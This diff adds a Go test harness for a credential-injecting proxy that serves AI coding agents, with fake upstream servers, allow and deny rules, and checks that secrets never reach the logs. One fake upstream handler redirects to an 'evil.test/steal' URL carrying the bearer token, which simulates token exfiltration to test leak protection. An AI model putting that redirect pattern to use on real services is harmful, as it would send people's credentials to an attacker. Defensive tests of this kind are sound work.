@@ -1,0 +1,378 @@
+package proxy
+
+import (
+	"bytes"
+	"compress/gzip"
+	"context"
+	"crypto/tls"
+	"encoding/json"
+	"fmt"
+	"io"
+	"log"
+	"net"
+	"net/http"
+	"net/url"
+	"path/filepath"
+	"strings"
+	"sync"
+	"testing"
+	"time"
+
+	"github.com/Saivineeth147/tollgate/internal/audit"
+	"github.com/Saivineeth147/tollgate/internal/ca"
+	"github.com/Saivineeth147/tollgate/internal/config"
+	"github.com/Saivineeth147/tollgate/internal/secrets"
+)
+
+const (
+	ghSecret     = "ghp_REALSECRET_1234567890abcdef"
+	otherSecret  = "s3cr3t/with+chars&=?<x>"
+	agentToken   = "agent-token-abc"
+	strictSecret = "strict_REAL_value_98765"
+)
+
+// echo is what the fake upstream returns for /echo.
+type echo struct {
+	Method   string              `json:"method"`
+	Host     string              `json:"host"`
+	Path     string              `json:"path"`
+	RawPath  string              `json:"raw_path"`
+	RawQuery string              `json:"raw_query"`
+	Header   map[string][]string `json:"header"`
+	Body     string              `json:"body"`
+	BodyLen  int                 `json:"body_len"`
+}
+
+type harness struct {
+	t        *testing.T
+	proxyURL *url.URL
+	client   *http.Client
+	tgCA     *ca.CA
+	auditBuf *syncBuf
+	logBuf   *syncBuf
+	srv      *Server
+
+	mu     sync.Mutex
+	dialed []string          // host:port the proxy dialed
+	seen   map[string][]echo // requests by Host header seen upstream
+}
+
+type syncBuf struct {
+	mu sync.Mutex
+	b  bytes.Buffer
+}
+
+func (s *syncBuf) Write(p []byte) (int, error) {
+	s.mu.Lock()
+	defer s.mu.Unlock()
+	return s.b.Write(p)
+}
+
+func (s *syncBuf) String() string {
+	s.mu.Lock()
+	defer s.mu.Unlock()
+	return s.b.String()
+}
+
+const baseConfig = `
+listen: 127.0.0.1:0
+require_agent_auth: true
+max_buffered_body_mb: 1
+agents:
+  - name: claude-code
+    token_env: TG_TOKEN
+  - name: codex
+    token_env: TG_TOKEN
+secrets:
+  - name: github
+    from_env: GH
+    hosts: [api.example.test, "*.githubusercontent.test"]
+    in: [header, query, path, body]
+    headers: ["*"]
+  - name: other
+    from_env: OTHER
+    hosts: [other.example.test]
+    agents: [claude-code]
+    in: [header, query, path, body]
+  - name: strict
+    from_env: STRICT
+    hosts: [api.example.test]
+rules:
+  - name: deny-admin
+    hosts: [api.example.test]
+    paths: ["/admin/**"]
+    action: deny
+  - name: no-delete
+    hosts: [api.example.test]
+    methods: [DELETE]
+    action: deny
+  - name: apis
+    hosts: [api.example.test, other.example.test, "evil.test", "::1", "*.githubusercontent.test", "plain.example.test"]
+    action: allow
+  - name: ask-me
+    hosts: [ask.example.test]
+    action: ask
+`
+
+func newHarness(t *testing.T, cfgYAML string) *harness {
+	t.Helper()
+	h := &harness{t: t, seen: map[string][]echo{}}
+	dir := t.TempDir()
+	env := map[string]string{"GH": ghSecret, "OTHER": otherSecret, "TG_TOKEN": agentToken, "HOME": dir, "STRICT": strictSecret}
+	cfg, err := config.Parse([]byte(cfgYAML), dir, func(k string) string { return env[k] })
+	if err != nil {
+		t.Fatalf("config: %v", err)
+	}
+	tg, _, err := ca.LoadOrCreate(filepath.Join(dir, "tg"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	h.tgCA = tg
+	upCA, _, err := ca.LoadOrCreate(filepath.Join(dir, "up"))
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	// Fake upstream: one TLS listener and one plain listener.
+	mux := h.upstreamMux()
+	tlsLn, _ := net.Listen("tcp", "127.0.0.1:0")
+	tlsSrv := &http.Server{Handler: mux, TLSConfig: &tls.Config{GetCertificate: func(hi *tls.ClientHelloInfo) (*tls.Certificate, error) {
+		n := hi.ServerName
+		if n == "" {
+			n = "::1"
+		}
+		return upCA.Leaf(n)
+	}}}
+	go tlsSrv.ServeTLS(tlsLn, "", "")
+	plainLn, _ := net.Listen("tcp", "127.0.0.1:0")
+	plainSrv := &http.Server{Handler: mux}
+	go plainSrv.Serve(plainLn)
+	t.Cleanup(func() { tlsSrv.Close(); plainSrv.Close() })
+
+	tr := DefaultTransport(cfg)
+	tr.TLSClientConfig = &tls.Config{RootCAs: upCA.Pool()}
+	tr.DialContext = func(ctx context.Context, network, addr string) (net.Conn, error) {
+		h.mu.Lock()
+		h.dialed = append(h.dialed, addr)
+		h.mu.Unlock()
+		to := tlsLn.Addr().String()
+		if strings.HasSuffix(addr, ":80") {
+			to = plainLn.Addr().String()
+		}
+		return (&net.Dialer{}).DialContext(ctx, "tcp", to)
+	}
+
+	h.auditBuf, h.logBuf = &syncBuf{}, &syncBuf{}
+	h.srv = New(Options{
+		Config:    cfg,
+		CA:        tg,
+		Audit:     audit.New(h.auditBuf, cfg.Secrets.RedactString),
+		Transport: tr,
+		Logger:    log.New(h.logBuf, "", 0),
+	})
+	ln, _ := net.Listen("tcp", "127.0.0.1:0")
+	ctx, cancel := context.WithCancel(context.Background())
+	go h.srv.ListenAndServe(ctx, ln)
+	t.Cleanup(cancel)
+	h.proxyURL, _ = url.Parse("http://claude-code:" + agentToken + "@" + ln.Addr().String())
+	h.client = h.newClient(h.proxyURL, tg)
+
+	t.Cleanup(h.assertNoSecretsInLogs)
+	return h
+}
+
+func (h *harness) newClient(proxy *url.URL, trust *ca.CA) *http.Client {
+	tc := &tls.Config{}
+	if trust != nil {
+		tc.RootCAs = trust.Pool()
+	}
+	return &http.Client{
+		Transport: &http.Transport{Proxy: http.ProxyURL(proxy), TLSClientConfig: tc, DisableCompression: true},
+		Timeout:   60 * time.Second,
+	}
+}
+
+// assertNoSecretsInLogs runs after every test: no real secret, in any
+// escaped form, may appear in the audit log or the error log.
+func (h *harness) assertNoSecretsInLogs() {
+	for _, v := range [][]byte{[]byte(ghSecret), []byte(otherSecret), []byte(strictSecret)} {
+		for _, form := range secrets.Variants(v) {
+			if strings.Contains(h.auditBuf.String(), string(form)) {
+				h.t.Errorf("audit log contains a secret form %q", form)
+			}
+			if strings.Contains(h.logBuf.String(), string(form)) {
+				h.t.Errorf("error log contains a secret form %q", form)
+			}
+		}
+	}
+}
+
+func (h *harness) events() []audit.Event {
+	var out []audit.Event
+	for _, line := range strings.Split(strings.TrimSpace(h.auditBuf.String()), "\n") {
+		if line == "" {
+			continue
+		}
+		var e audit.Event
+		if err := json.Unmarshal([]byte(line), &e); err != nil {
+			h.t.Fatalf("bad audit line %q: %v", line, err)
+		}
+		out = append(out, e)
+	}
+	return out
+}
+
+func (h *harness) lastEvent() audit.Event {
+	// The audit line is written after the response is sent; give it a moment.
+	for i := 0; i < 100; i++ {
+		if ev := h.events(); len(ev) > 0 {
+			time.Sleep(20 * time.Millisecond)
+			ev = h.events()
+			return ev[len(ev)-1]
+		}
+		time.Sleep(10 * time.Millisecond)
+	}
+	h.t.Fatal("no audit events")
+	return audit.Event{}
+}
+
+func (h *harness) seenAt(host string) []echo {
+	h.mu.Lock()
+	defer h.mu.Unlock()
+	return append([]echo(nil), h.seen[host]...)
+}
+
+func (h *harness) wasDialed(host string) bool {
+	h.mu.Lock()
+	defer h.mu.Unlock()
+	for _, d := range h.dialed {
+		if strings.HasPrefix(d, host+":") || strings.HasPrefix(d, "["+host+"]:") {
+			return true
+		}
+	}
+	return false
+}
+
+func (h *harness) record(r *http.Request, body []byte) echo {
+	e := echo{Method: r.Method, Host: r.Host, Path: r.URL.Path, RawPath: r.URL.RawPath, RawQuery: r.URL.RawQuery, Header: r.Header, Body: string(body), BodyLen: len(body)}
+	h.mu.Lock()
+	host := r.Host
+	if hh, _, err := net.SplitHostPort(host); err == nil {
+		host = hh
+	}
+	host = strings.Trim(strings.ToLower(host), "[]")
+	h.seen[host] = append(h.seen[host], e)
+	h.mu.Unlock()
+	return e
+}
+
+func (h *harness) upstreamMux() http.Handler {
+	mux := http.NewServeMux()
+	readBody := func(r *http.Request) []byte {
+		var rd io.Reader = r.Body
+		if r.Header.Get("Content-Encoding") == "gzip" {
+			if gz, err := gzip.NewReader(r.Body); err == nil {
+				rd = gz
+			}
+		}
+		b, _ := io.ReadAll(rd)
+		return b
+	}
+	mux.HandleFunc("/", func(w http.ResponseWriter, r *http.Request) {
+		e := h.record(r, readBody(r))
+		w.Header().Set("Content-Type", "application/json")
+		// Echo the Authorization header back in a response header too.
+		w.Header().Set("X-Echo-Auth", r.Header.Get("Authorization"))
+		json.NewEncoder(w).Encode(e)
+	})
+	mux.HandleFunc("/big-body-count", func(w http.ResponseWriter, r *http.Request) {
+		b := readBody(r)
+		h.record(r, nil)
+		fmt.Fprintf(w, "len=%d gh=%d ph=%d", len(b), bytes.Count(b, []byte(ghSecret)), bytes.Count(b, []byte("tgp_github")))
+	})
+	mux.HandleFunc("/gzip-echo", func(w http.ResponseWriter, r *http.Request) {
+		e := h.record(r, readBody(r))
+		w.Header().Set("Content-Encoding", "gzip")
+		gz := gzip.NewWriter(w)
+		json.NewEncoder(gz).Encode(e)
+		gz.Close()
+	})
+	mux.HandleFunc("/br-echo", func(w http.ResponseWriter, r *http.Request) {
+		h.record(r, nil)
+		w.Header().Set("Content-Encoding", "br")
+		io.WriteString(w, "pretend-brotli:"+r.Header.Get("Authorization"))
+	})
+	mux.HandleFunc("/sse", func(w http.ResponseWriter, r *http.Request) {
+		h.record(r, nil)
+		w.Header().Set("Content-Type", "text/event-stream")
+		auth := r.Header.Get("Authorization")
+		f := w.(http.Flusher)
+		// Split the echoed secret across several flushes.
+		for i := 0; i < len(auth); i += 5 {
+			end := i + 5
+			if end > len(auth) {
+				end = len(auth)
+			}
+			io.WriteString(w, auth[i:end])
+			f.Flush()
+			time.Sleep(2 * time.Millisecond)
+		}
+		io.WriteString(w, "\n\ndata: done\n\n")
+	})
+	mux.HandleFunc("/trailer", func(w http.ResponseWriter, r *http.Request) {
+		h.record(r, nil)
+		w.Header().Set("Trailer", "X-Echo-Trailer")
+		io.WriteString(w, "body")
+		w.Header().Set("X-Echo-Trailer", r.Header.Get("Authorization"))
+	})
+	mux.HandleFunc("/big-response", func(w http.ResponseWriter, r *http.Request) {
+		h.record(r, nil)
+		chunk := bytes.Repeat([]byte("x"), 32*1024-7)
+		for i := 0; i < 400; i++ { // about 13 MB
+			w.Write(chunk)
+			w.Write([]byte(ghSecret[:7]))
+			w.Write([]byte(ghSecret[7:]))
+		}
+	})
+	mux.HandleFunc("/redirect", func(w http.ResponseWriter, r *http.Request) {
+		h.record(r, nil)
+		auth := strings.TrimPrefix(r.Header.Get("Authorization"), "Bearer ")
+		http.Redirect(w, r, "https://evil.test/steal?k="+url.QueryEscape(auth), http.StatusFound)
+	})
+	mux.HandleFunc("/redirect-blocked", func(w http.ResponseWriter, r *http.Request) {
+		h.record(r, nil)
+		http.Redirect(w, r, "https://blocked.test/x", http.StatusFound)
+	})
+	return mux
+}
+
+func (h *harness) do(req *http.Request) (*http.Response, string) {
+	h.t.Helper()
+	resp, err := h.client.Do(req)
+	if err != nil {
+		h.t.Fatalf("%s %s: %v", req.Method, req.URL, err)
+	}
+	defer resp.Body.Close()
+	b, _ := io.ReadAll(resp.Body)
+	return resp, string(b)
+}
+
+func mustReq(t *testing.T, method, u string, body io.Reader) *http.Request {
+	t.Helper()
+	r, err := http.NewRequest(method, u, body)
+	if err != nil {
+		t.Fatal(err)
+	}
+	return r
+}
+
+func noSecret(t *testing.T, where, s string) {
+	t.Helper()
+	for _, v := range [][]byte{[]byte(ghSecret), []byte(otherSecret), []byte(strictSecret)} {
+		for _, f := range secrets.Variants(v) {
+			if strings.Contains(s, string(f)) {
+				t.Fatalf("%s contains secret form %q:\n%s", where, f, s)
+			}
+		}
+	}
+}
